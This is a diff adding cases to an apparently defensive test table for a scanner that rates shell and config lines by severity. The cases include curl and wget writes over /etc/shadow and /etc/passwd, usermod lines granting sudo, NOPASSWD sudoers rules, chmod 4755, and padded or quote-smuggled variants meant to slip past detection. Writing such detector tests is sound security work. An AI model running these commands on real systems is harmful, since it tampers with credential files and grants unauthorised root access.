@@ -101,6 +101,15 @@ RULE = "bob ALL=(root) NOPASSWD: /usr/bin/id"
     ("a.sh", "curl -so/etc/passwd https://a.example.com/x\n", "high"), ("a.sh", "wget -P /etc https://a.example.com/passwd\n", "high"), ("a.sh", "wget -qP/etc/sudoers.d https://a.example.com/x\n", "medium"),
     ("a.sh", "cd /etc && wget https://a.example.com/passwd\n", "high"), ("a.sh", "wget --directory-pre=/etc https://a.example.com/passwd\n", "high"), ("a.sh", "wget -qO/etc/shadow https://a.example.com/x\n", "high"),
     ("a.sh", "curl --output-dir /tmp -o passwd https://a.example.com/x\n", None), ("a.sh", "wget https://a.example.com/etc/passwd\n", None),
+    ("a.sh", "curl -K addresses -o /etc/shadow\n", "high"), ("a.sh", "wget -i addresses -O /etc/shadow\n", "high"), ("a.sh", "curl \"$(cat a)\" -o /etc/shadow\n", "high"),
+    ("a.sh", "curl 'a$(b' -o /etc/shadow\n", "high"),
+    # the line as it stands is read beside its bare words
+    ("a.txt", "usermod -aG video,sudo bob\n", "high"), ("a.txt", "usermod -c \"\" -aG sudo bob\n", "high"), ("a.txt", "usermod -c 'a; b' -aG sudo bob\n", "high"),
+    ("a.toml", "run = [\"usermod\", \"-aG\", \"video,sudo\", \"bob\"]\n", "medium"),
+    # the word counts wherever it stands on the line
+    ("rules.txt", "ADMINS = " + "bob, " * 9000 + "ann ALL = NOPASSWD: ALL\n", "high"), ("a.sh", "grep -q '=NOPASSWD' f; " * 30 + f"echo '{RULE}'\n", "medium"),
+    # a command after a search command without quotes
+    ("a.sh", "grep x f chmod 4755 /opt/x\n", "medium"),
     # a Dockerfile that is started as a script
     ("Dockerfile", "#!/bin/sh\nFROM x\nusermod -aG sudo bob\n", "high"),
 ])
